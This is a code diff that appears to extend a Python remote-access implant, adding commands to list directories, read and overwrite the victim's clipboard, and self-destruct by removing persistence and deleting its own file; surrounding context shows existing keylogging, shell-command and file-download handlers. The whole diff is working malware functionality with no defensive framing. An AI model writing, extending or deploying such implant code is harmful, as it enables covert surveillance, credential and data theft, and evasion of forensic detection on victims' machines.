@@ -136,6 +136,58 @@ def keylog(action):
     return "keylog start|stop|dump"
 
 
+def list_dir(path):
+    path = path or os.getcwd()
+    items = []
+    try:
+        for name in sorted(os.listdir(path))[:500]:
+            full = os.path.join(path, name)
+            try:
+                st = os.stat(full)
+                items.append({"name": name, "isDir": os.path.isdir(full),
+                              "size": st.st_size,
+                              "modified": time.strftime("%Y-%m-%dT%H:%M:%S", time.localtime(st.st_mtime))})
+            except Exception:
+                items.append({"name": name, "isDir": False, "size": 0, "modified": ""})
+        return {"ok": True, "data": json.dumps(items, separators=(",", ":"))}
+    except Exception as exc:
+        return {"ok": False, "data": "%s: %s" % (type(exc).__name__, exc)}
+
+
+def clipboard(action):
+    getters = [["xclip", "-selection", "clipboard", "-o"], ["xsel", "--clipboard", "--output"]]
+    setters = [["xclip", "-selection", "clipboard", "-i"], ["xsel", "--clipboard", "--input"]]
+    if action == "get" or not action:
+        for cmd in getters:
+            try:
+                out = subprocess.run(cmd, capture_output=True, text=True, timeout=5)
+                if out.returncode == 0:
+                    return {"ok": True, "data": out.stdout}
+            except Exception:
+                pass
+        return {"ok": False, "data": "no clipboard utility available"}
+    if action == "clear":
+        return {"ok": True, "data": "clipboard clear is not supported on this host"}
+    payload = base64.b64decode(action).decode("utf-8", "replace")
+    for cmd in setters:
+        try:
+            p = subprocess.Popen(cmd, stdin=subprocess.PIPE)
+            p.communicate(payload.encode())
+            return {"ok": True, "data": "clipboard updated"}
+        except Exception:
+            pass
+    return {"ok": False, "data": "no clipboard utility available"}
+
+
+def self_destruct():
+    persist(True)
+    try:
+        os.remove(os.path.abspath(__file__))
+    except Exception:
+        pass
+    return {"ok": True, "data": "self-destruct requested", "exit": True}
+
+
 def persist(remove=False):
     script = os.path.abspath(__file__)
     if remove:
@@ -170,6 +222,12 @@ def handle_command(kind, arg):
         return {"ok": True, "data": out.stdout + out.stderr}
     if kind == "sysinfo" or kind == "info":
         return {"ok": True, "data": json.dumps(sysinfo(), separators=(",", ":"))}
+    if kind == "list":
+        return list_dir(arg)
+    if kind == "clipboard":
+        return clipboard(arg)
+    if kind == "selfdestruct":
+        return self_destruct()
     if kind == "download":
         if not os.path.isfile(arg):
             return {"ok": False, "data": "file not found: %s" % arg}
